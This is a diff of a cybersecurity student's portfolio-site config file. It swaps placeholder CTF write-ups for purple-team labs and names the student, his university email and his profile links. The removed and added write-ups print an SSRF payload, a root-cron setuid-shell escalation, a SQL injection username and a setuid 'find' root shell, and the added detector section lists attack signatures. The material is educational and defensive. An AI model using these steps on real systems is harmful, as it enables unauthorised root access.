@@ -5,147 +5,130 @@
    ========================================================= */
 window.SITE = {
   name: "Serhat",
+  fullName: "Yusuf Serhat Tümtürk",
   role: "Cybersecurity Specialist & Security Researcher",
-  location: "Istanbul, TR",
-  email: "contact@example.com",           // TODO: your real address
+  location: "Ankara, TR",
+  email: "2025481015@cumhuriyet.edu.tr",
   cv: "assets/cv.pdf",
   githubUser: "Serhat-92",                // used for live GitHub stats
 
   bio: [
-    "Security practitioner focused on offensive testing and the defensive lessons it produces.",
-    "Methodical: enumerate thoroughly, assume nothing, document everything.",
+    "Cybersecurity practitioner focused on purple teaming: I reproduce real attack techniques in isolated labs, then build the detections that catch them.",
+    "Every lab is mapped to MITRE ATT&CK and measured — attack → detect → measure → harden.",
   ],
 
-  domains: ["Penetration Testing", "Network Security", "Vulnerability Research"],
+  domains: ["Purple Teaming", "Offensive Security", "Detection Engineering"],
 
   skills: {
-    offensive: ["Burp Suite", "Metasploit", "BloodHound", "Impacket", "ffuf", "sqlmap"],
-    network: ["Nmap", "Wireshark", "Suricata", "Zeek", "pfSense"],
-    research: ["Ghidra", "AFL++", "Semgrep", "GDB/pwndbg"],
-    languages: ["Python", "Bash", "Go", "C", "PowerShell"],
+    frameworks: ["MITRE ATT&CK", "Sigma", "GTFOBins"],
+    offensive: ["Kali Linux", "Nmap", "Privilege Escalation", "Web App Security"],
+    defensive: ["auditd", "Log Analysis", "Honeypots", "Detection Rules"],
+    languages: ["Python", "Go", "Bash"],
   },
 
   socials: [
     { label: "GitHub", url: "https://github.com/Serhat-92" },
-    { label: "LinkedIn", url: "https://www.linkedin.com/" },        // TODO
-    { label: "TryHackMe", url: "https://tryhackme.com/" },           // TODO
-    { label: "HackTheBox", url: "https://app.hackthebox.com/" },     // TODO
+    { label: "LinkedIn", url: "https://www.linkedin.com/in/yusuf-serhat-t%C3%BCmt%C3%BCrk-74a562378" },
+    { label: "TryHackMe", url: "https://tryhackme.com/p/SERHAT" },
+    { label: "HackTheBox", url: "https://profile.hackthebox.com/profile/019f398f-1caf-7190-b494-401e87dd1dde" },
   ],
 
-  /* Placeholder platform stats — replace with your own numbers.
-     GitHub numbers are fetched live from the public API when possible. */
+  /* Platform stats — snapshot taken 1 Dec 2026. Update by hand.
+     GitHub numbers and recent repos are fetched live from the public API. */
   stats: {
-    tryhackme: { rank: "Top 2%", rooms: 214, badges: 38, streak: 96, level: "0xD [GOD]", progress: 86, url: "https://tryhackme.com/" },
-    hackthebox: { rank: "Pro Hacker", owned: 72, rootFlags: 61, userFlags: 70, global: "#1,204", progress: 68, url: "https://app.hackthebox.com/" },
-    github: { repos: 24, followers: 41, stars: 187, contributions: 1342, url: "https://github.com/Serhat-92" },
+    tryhackme: {
+      user: "SERHAT", big: "Bronze", bigLabel: "highest league · Top 80%",
+      rows: [["ranking", "Top 80%"], ["activity", "37 events / yr"], ["best streak", "1 day"], ["joined", "Nov 2026"]],
+      url: "https://tryhackme.com/p/SERHAT",
+    },
+    hackthebox: {
+      user: "Rufu92", big: "Lvl 8", bigLabel: "Beginner · 1,800 XP",
+      rows: [["rank", "Beginner"], ["total XP", "1,800"], ["grade", "2 / 3"], ["badge", "Unwavering User"]],
+      progress: 58, progressLabel: "175 / 302 XP to Lvl 9",
+      url: "https://profile.hackthebox.com/profile/019f398f-1caf-7190-b494-401e87dd1dde",
+    },
+    github: { repos: 0, followers: 0, url: "https://github.com/Serhat-92" },
   },
 
+  /* Certificates — newest first. `code` is the short badge label. */
   certs: [
-    { code: "OSCP", name: "Offensive Security Certified Professional", issuer: "OffSec", year: "2025", status: "verified", id: "OS-XXXXX", verify: "https://www.credential.net/" },
-    { code: "eJPT", name: "eLearnSecurity Junior Penetration Tester", issuer: "INE Security", year: "2023", status: "verified", id: "EJPT-XXXX", verify: "https://verified.elearnsecurity.com/" },
-    { code: "SEC+", name: "CompTIA Security+ (SY0-701)", issuer: "CompTIA", year: "2023", status: "verified", id: "COMP001XXXX", verify: "https://www.certmetrics.com/comptia/public/verification.aspx" },
-    { code: "CRTO", name: "Certified Red Team Operator", issuer: "Zero-Point Security", year: "2026", status: "in-progress", id: "—", verify: "https://eu.badgr.com/" },
+    { code: "SKP", name: "Kariyer Buluşmaları Katılım Belgesi", en: "Career Meetings — participation", issuer: "Sektör Kampüste · T.C. Sanayi ve Teknoloji Bakanlığı & YÖK", date: "Dec 2026", id: "42739039299199", verify: "https://drdogrulama.sanayi.gov.tr/en/verify/42739039299199/" },
+    { code: "CISCO", name: "Introduction to Cybersecurity", en: "", issuer: "Cisco Networking Academy · Credly", date: "Nov 2026", id: "Credly badge", verify: "https://www.credly.com/badges/62e97368-53b7-47b1-b2a3-6041052382bb" },
+    { code: "SKB", name: "Web Uygulama Güvenliği", en: "Web Application Security", issuer: "Siber Kulüpler Birliği", date: "Aug 2026", id: "SKB-2026-7BYCJ", verify: "https://siberkulupler.com/cert/SKB-2026-7BYCJ" },
+    { code: "SCÜ", name: "Siber Güvenlik ve Dijital Farkındalık Eğitimi", en: "Cybersecurity & Digital Awareness", issuer: "SCÜ Şarkışla Bilim, Sanat ve Kültür Kulübü", date: "Apr 2026", id: "SA-2026-05-11117", verify: "https://sertifikapp.com/certificate/SA-2026-05-11117" },
+    { code: "GY", name: "Siber Güvenliğe Giriş", en: "Introduction to Cybersecurity (exam)", issuer: "Turkcell Geleceği Yazanlar", date: "Apr 2026", id: "2586d730…5088", verify: "https://gelecegiyazanlar.turkcell.com.tr/sertifika/2586d730f3a94c42b37998c2dd8d5088" },
+    { code: "SKB", name: "Offensive Security Haftası Sınavı", en: "Offensive Security Week — exam", issuer: "Siber Kulüpler Birliği", date: "Mar 2026", id: "SKB-2026-IXG0A", verify: "https://siberkulupler.com/cert/SKB-2026-IXG0A" },
+    { code: "UDMY", name: "Etik Hacker Olma Kursu", en: "Ethical Hacking course · 30.5 h", issuer: "Udemy · Atıl Samancıoğlu, Academy Club", date: "Mar 2026", id: "UC-5b7eea42…1c71", verify: "https://www.udemy.com/certificate/UC-5b7eea42-a445-4c8b-a2e8-a66e2f1c1c71/" },
+    { code: "SKB", name: "Offensive Security Haftası", en: "Offensive Security Week", issuer: "Siber Kulüpler Birliği", date: "Mar 2026", id: "SKB-2026-DWTDK", verify: "https://siberkulupler.com/cert/SKB-2026-DWTDK" },
   ],
 
-  pgp: {
-    fingerprint: "4A2F 9C1E 7B3D 0E85 A6F1  22C9 8D4B E013 5F7A 91C6",
-    key: `-----BEGIN PGP PUBLIC KEY BLOCK-----
+  /* PGP — set to { fingerprint: "...", key: `-----BEGIN PGP...` } to enable
+     the "Copy PGP Public Key" button. null hides it everywhere. */
+  pgp: null,
 
-mDMEZxXKfhYJKwYBBAHaRw8BAQdAk3V9sPLACEHOLDERKEYREPLACEWITHYOUROWN
-tCBTZXJoYXQgPGNvbnRhY3RAZXhhbXBsZS5jb20+iJAEExYIADgWIQRKL5wee
-z0OhabxIsmNS+ATX3qRxgUCZxXKfgIbAwULCQgHAgYVCgkICwIEFgIDAQIeAQIXgAAK
-CRCNS+ATX3qRxk3pAQDPLACEHOLDERzLmM2R1YnN0aXR1dGV5b3Vya2V5aGVyZQ==
-=PLHD
------END PGP PUBLIC KEY BLOCK-----`,
-  },
-
-  /* Projects: type = tool | disclosure | writeup
-     Write-ups carry a `body` array rendered in Reader Mode. */
+  /* Projects. type: lab | tool | writeup (filters are built from the types present).
+     Projects with a `body` open in Reader Mode. */
   projects: [
     {
-      id: "phantom-recon",
-      type: "tool",
-      title: "PhantomRecon",
-      summary: "Asynchronous recon framework that chains subdomain discovery, port scanning and HTTP fingerprinting into a single graph of the attack surface.",
-      tags: ["Go", "Recon", "OSINT"],
-      meta: "★ 142 · MIT",
-      url: "https://github.com/Serhat-92",
-    },
-    {
-      id: "cve-placeholder",
-      type: "disclosure",
-      title: "Auth Bypass in an Open-Source CMS",
-      summary: "Path-normalisation flaw allowed unauthenticated access to admin API routes. Coordinated disclosure, patched within 21 days.",
-      tags: ["Web", "Auth", "CVSS 9.1"],
-      meta: "CVE-2025-XXXXX",
-      severity: "critical",
-      url: "#",
-    },
-    {
-      id: "htb-forge-writeup",
-      type: "writeup",
-      title: "HTB: Obsidian — SSRF to Root",
-      summary: "Chaining a blind SSRF in a PDF renderer with an exposed internal metadata service, then abusing a writable cron path for root.",
-      tags: ["HackTheBox", "SSRF", "Linux PrivEsc"],
-      meta: "12 min read",
-      date: "2026-09-14",
-      difficulty: "Medium",
+      id: "t1548-purple-lab",
+      type: "lab",
+      title: "T1548.001 Purple Lab — Setuid/Setgid Abuse",
+      summary: "End-to-end purple team lab for setuid/setgid privilege escalation: Bash exploit, auditd + Sigma detection, a Go scanner that ranks risky binaries, and Python precision/recall measurement.",
+      tags: ["MITRE T1548.001", "Bash", "Go", "Python", "auditd", "Sigma"],
+      meta: "Linux PrivEsc",
+      date: "Aug 2026",
+      url: "https://github.com/Serhat-92/T1548.001-purple-lab",
       body: [
-        { t: "p", v: "Obsidian is a medium Linux box built around a document-conversion service. The path to root is a classic lesson in why <code>internal-only</code> is not a security boundary." },
-        { t: "callout", v: "TL;DR — Blind SSRF in the HTML→PDF renderer → read internal metadata API → leaked deploy credentials → SSH → writable script executed by root's cron." },
-        { t: "h2", v: "1. Enumeration" },
-        { t: "p", v: "A full TCP scan reveals only SSH and a web application. Always scan every port — the defaults miss more than you think." },
-        { t: "code", lang: "bash", v: "nmap -p- --min-rate 5000 -sCV -oA scans/full 10.10.11.42\n\nPORT   STATE SERVICE VERSION\n22/tcp open  ssh     OpenSSH 9.2p1 Debian\n80/tcp open  http    nginx 1.24.0\n|_http-title: Obsidian — Document Studio" },
-        { t: "h2", v: "2. Finding the SSRF" },
-        { t: "p", v: "The app converts user-supplied HTML to PDF with a headless browser. Injecting an <code>&lt;iframe&gt;</code> pointing at our listener confirms server-side requests are made." },
-        { t: "code", lang: "python", v: "import requests\n\npayload = '<iframe src=\"http://127.0.0.1:8080/api/v1/config\" width=1000 height=1000></iframe>'\nr = requests.post(\n    \"http://obsidian.htb/convert\",\n    data={\"html\": payload},\n    timeout=15,\n)\nopen(\"leak.pdf\", \"wb\").write(r.content)\nprint(f\"[+] saved {len(r.content)} bytes\")" },
-        { t: "p", v: "The rendered PDF contains the internal config endpoint, including a deploy user's SSH password." },
-        { t: "h2", v: "3. Privilege Escalation" },
-        { t: "p", v: "<code>pspy</code> shows root running <code>/opt/backup/rotate.sh</code> every minute. The directory is group-writable by <code>deploy</code>." },
-        { t: "code", lang: "bash", v: "ls -la /opt/backup/\ndrwxrwxr-x 2 root deploy 4096 Sep 14 10:02 .\n\necho 'cp /bin/bash /tmp/rb && chmod +s /tmp/rb' >> /opt/backup/rotate.sh\nsleep 60 && /tmp/rb -p\nrb-5.2# id\nuid=1001(deploy) gid=1001(deploy) euid=0(root)" },
-        { t: "h2", v: "Remediation" },
-        { t: "ul", v: ["Disable network access for the PDF renderer or allow-list outbound hosts.", "Never expose secrets through internal HTTP endpoints without authentication.", "Scripts executed by root must be owned and writable only by root."] },
+        { t: "p", v: "It started with one question: <em>how does a user gain root privileges without being root — and how would I notice as a defender?</em> Instead of memorising the answer, I built it end to end: prepare a vulnerable binary, become root with it, then catch the same attack in the logs and automatically find risky files on the system." },
+        { t: "callout", v: "One technique, four stages: attack → detect → measure → harden. Built and tested on an isolated Kali Linux VM." },
+        { t: "h2", v: "Why this technique?" },
+        { t: "p", v: "Editing <code>/etc/sudoers</code> requires root, but setting the setuid bit on <em>your own</em> file does not. That makes it a cheap but effective path for an attacker — a detail from the ATT&CK page worth digging into." },
+        { t: "h2", v: "What's in the repo" },
+        { t: "ul", v: ["lab/ (Bash) — builds a vulnerable setuid binary and exploits it the GTFOBins way", "detection/ (auditd + Sigma) — rules for setting setuid via chmod and for EUID≠UID execution", "detection/test/ (Python) — measures rule accuracy against labelled events (precision/recall/F1)", "scanner/ (Go) — finds every setuid/setgid binary, matches against GTFOBins and assigns a risk score", "reporting/ (Python) — turns the scan output into a readable HTML report"] },
+        { t: "h2", v: "1. Attack — user to root" },
+        { t: "p", v: "A setuid <code>find</code> opens a root shell with the classic GTFOBins trick. Note that <code>uid</code> stays 1000 while <code>euid</code> becomes 0." },
+        { t: "code", lang: "bash", v: "$ ./lab/scenario_gtfobins.sh\nuid=1000(kali) gid=1000(kali) euid=0(root) ...\n[+] EUID=0 — exploit SUCCESSFUL" },
+        { t: "h2", v: "2. Scan — find the risky binaries" },
+        { t: "code", lang: "bash", v: "$ sudo ./bin/setuid-scan --root / --format table\nRISK  GTFO  MODE        PATH\n90    YES   -rwsr-xr-x  /opt/setuid-lab/find\n30    -     -rwsr-xr-x  /usr/bin/sudo\n30    -     -rwsr-xr-x  /usr/bin/passwd" },
+        { t: "h2", v: "3. Detect — auditd catches it" },
+        { t: "p", v: "The user setting setuid on their own file, and the privileged execution where <code>uid</code> and <code>euid</code> don't match:" },
+        { t: "code", lang: "bash", v: "syscall=fchmodat ... a2=suid,0755 ... auid=kali uid=kali comm=chmod key=t1548_001_chmod\nsyscall=execve  ... auid=kali uid=kali euid=root comm=find exe=/opt/setuid-lab/find" },
+        { t: "h2", v: "4. Measure — how accurate is the rule?" },
+        { t: "code", lang: "bash", v: "$ python3 detection/test/evaluate.py\nprecision=1.0  recall=1.0  f1=1.0" },
+        { t: "h2", v: "Lessons learned" },
+        { t: "ul", v: ["Modern chmod uses the fchmodat syscall — my first auditd rule looked for the mode in the wrong argument and missed the attack.", "Go's FileMode.String() shows setuid as a 'u' prefix, so I wrote my own ls -l style symbolic output.", "auditd can't correlate EUID≠UID inside a single rule, so capture lives in the rule and interpretation in analysis (Sigma / ausearch)."] },
       ],
     },
     {
-      id: "packet-warden",
-      type: "tool",
-      title: "PacketWarden",
-      summary: "Lightweight Suricata rule-tuning assistant that replays PCAPs, scores rule noise and suggests thresholds to cut false positives.",
-      tags: ["Python", "Suricata", "Blue Team"],
-      meta: "★ 45 · GPL-3.0",
-      url: "https://github.com/Serhat-92",
-    },
-    {
-      id: "thm-sqli-writeup",
-      type: "writeup",
-      title: "THM: Crimson Vault — Second-Order SQLi",
-      summary: "A username stored safely at registration becomes a SQL injection when reused unsanitised in the password-reset query.",
-      tags: ["TryHackMe", "SQLi", "Web"],
-      meta: "8 min read",
-      date: "2026-07-02",
-      difficulty: "Hard",
+      id: "t1595-purple-lab",
+      type: "lab",
+      title: "T1595 Purple Lab — Active Scanning",
+      summary: "Red-team scanners paired with a detection engine, each mapped to an ATT&CK sub-technique: port/banner scanning, banner→CVE vulnerability scanning and wordlist brute-force — all caught via flow logs.",
+      tags: ["MITRE T1595", "Python", "Detection", "Honeypot", "17 tests"],
+      meta: "Reconnaissance",
+      date: "Aug 2026",
+      url: "https://github.com/Serhat-92/t1595-purple-lab",
       body: [
-        { t: "p", v: "Second-order injection is easy to miss: the payload is stored harmlessly, then executed later in a completely different code path." },
-        { t: "h2", v: "The vulnerable flow" },
-        { t: "p", v: "Registration uses a parameterised query. The password-reset feature, however, builds its query with string formatting from the stored username." },
-        { t: "code", lang: "python", v: "# reset.py (vulnerable)\nuser = db.fetch_one(\"SELECT username FROM users WHERE id = ?\", (uid,))\nq = f\"UPDATE users SET password = '{new_hash}' WHERE username = '{user}'\"\ndb.execute(q)  # <-- stored value reused unsafely" },
-        { t: "h2", v: "Exploitation" },
-        { t: "p", v: "Register a user whose name closes the string and rewrites the WHERE clause to target <code>admin</code>:" },
-        { t: "code", lang: "sql", v: "-- username at registration\nadmin'-- -\n\n-- resulting query on reset\nUPDATE users SET password = '$2b$12$...' WHERE username = 'admin'-- -'" },
-        { t: "h2", v: "Fix" },
-        { t: "ul", v: ["Parameterise every query, including ones built from 'trusted' database values.", "Treat stored data as untrusted input at each sink."] },
+        { t: "p", v: "A purple team lab that implements <strong>MITRE ATT&CK T1595 (Active Scanning)</strong> end to end: tools that <em>generate</em> the attack on one side (red) and an engine that <em>detects</em> it on the other (blue). Every module maps one-to-one to an ATT&CK sub-technique." },
+        { t: "callout", v: "Runs only on 127.0.0.1 — target, scanners and detector are all on the same machine, under your control. Built for learning and improving defensive capability." },
+        { t: "h2", v: "The purple loop" },
+        { t: "p", v: "The attacker scans → the honeypot target writes every connection to a flow log → the detector analyses the log and raises an ATT&CK-tagged alert." },
+        { t: "ul", v: ["T1595.001 Scanning IP Blocks — ip_scanner.py ↔ detect_port_scan", "T1595.002 Vulnerability Scanning — vuln_scanner.py (banner→CVE + active probe) ↔ detect_vuln_scan", "T1595.003 Wordlist Scanning — wordlist_scanner.py ↔ detect_wordlist_scan"] },
+        { t: "h2", v: "Run the full demo" },
+        { t: "code", lang: "bash", v: "python -m venv .venv && source .venv/bin/activate\npip install -r requirements-dev.txt\n\n# start target, scan, detect, shut down — one screen\npython orchestrator.py" },
+        { t: "h2", v: "Or component by component" },
+        { t: "code", lang: "bash", v: "python lab/target_server.py                                   # honeypot target\npython attacker/ip_scanner.py --host 127.0.0.1 --ports 2120-2170\npython -m attacker.vuln_scanner --host 127.0.0.1 --ports 2121,2222,8080,8081\npython -m attacker.wordlist_scanner --host 127.0.0.1 --port 8080\npython -m detector.run --log logs/flow.jsonl                  # detects all three" },
+        { t: "h2", v: "How detection works" },
+        { t: "p", v: "<strong>Port scan — sliding window.</strong> Each source IP is tracked separately; events older than <code>window_seconds</code> drop off. If the number of <em>distinct</em> ports in the window crosses the threshold, a single T1595.001 alert fires (no alert storms)." },
+        { t: "p", v: "<strong>Vulnerability scan — signatures.</strong> Instead of counting doors, the detector inspects payloads for known attack signatures: <code>${jndi:</code> (Log4Shell), <code>../</code> (path traversal), <code>' OR '1'='1</code> (SQLi), <code>() {</code> (Shellshock) — a small model of how real WAF/IDS engines work." },
+        { t: "p", v: "<strong>Wordlist scan — 404 burst.</strong> Same sliding-window logic, but counting distinct <em>paths</em> that mostly return 404." },
+        { t: "h2", v: "Design decision: why a honeypot target?" },
+        { t: "p", v: "Application logs only see connections to open ports; probes to closed ports are rejected by the OS and stay invisible. In the real world firewall logs, PCAP or honeypots catch scans — so the target listens on a wide port range and records every touch, no admin rights or Npcap required." },
+        { t: "h2", v: "Tests" },
+        { t: "code", lang: "bash", v: "python -m pytest -v\n# 17 unit tests for detector/rules.py\n#  6 × detect_port_scan · 6 × detect_vuln_scan · 5 × detect_wordlist_scan" },
+        { t: "h2", v: "Roadmap" },
+        { t: "ul", v: ["PCAP adapter for the detector (scapy) — the rules engine is input-agnostic", "Web dashboard for alert visualisation", "Demo recording"] },
       ],
-    },
-    {
-      id: "router-disclosure",
-      type: "disclosure",
-      title: "Command Injection in SOHO Router Firmware",
-      summary: "Unsanitised hostname field in the diagnostics page led to authenticated RCE as root. Disclosed via vendor PSIRT.",
-      tags: ["IoT", "Firmware", "RCE"],
-      meta: "Advisory · 2025",
-      severity: "high",
-      url: "#",
     },
   ],
 };
